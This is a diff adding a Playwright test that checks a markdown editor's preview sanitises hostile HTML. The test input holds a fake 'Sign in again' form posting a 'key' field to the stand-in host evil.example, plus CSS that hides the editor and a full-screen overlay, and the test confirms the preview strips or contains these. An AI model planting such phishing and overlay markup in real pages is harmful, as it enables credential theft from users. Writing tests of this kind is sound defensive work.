@@ -118,6 +118,19 @@ test('markdown editor: the preview contacts no other site until asked', async ({
   expect(asked).not.toContain('new.example');
 });
 
+test('markdown editor: the preview shows no forms and stays in its box', async ({ page }) => {
+  await openTool(page, 'markdown-editor');
+  await page.locator('textarea').fill('<form action="https://evil.example/"><p>Sign in again</p><input name="key"><button>Continue</button></form>\n\n<style>textarea{display:none}</style>\n\n<div id="cover" style="position:fixed;inset:0;background:red">cover</div>\n\n- [x] done');
+  const preview = page.locator('.md-preview');
+  await expect(preview).toContainText('Sign in again');
+  await expect(preview.locator('form, style, button, input:not([type="checkbox"])')).toHaveCount(0);
+  await expect(preview.getByRole('checkbox')).toBeDisabled();
+  await expect(page.locator('textarea')).toBeVisible();
+  const [box, cover] = [await preview.boundingBox(), await preview.getByText('cover', { exact: true }).boundingBox()];
+  expect(cover!.width).toBeLessThanOrEqual(box!.width);
+  expect(cover!.height).toBeLessThanOrEqual(box!.height);
+});
+
 test('image resizer: percent, zip', async ({ page }) => {
   await openTool(page, 'image-resizer');
   await page.setInputFiles('input[type=file]', [F + 'landscape.jpg', F + 'portrait.webp']);
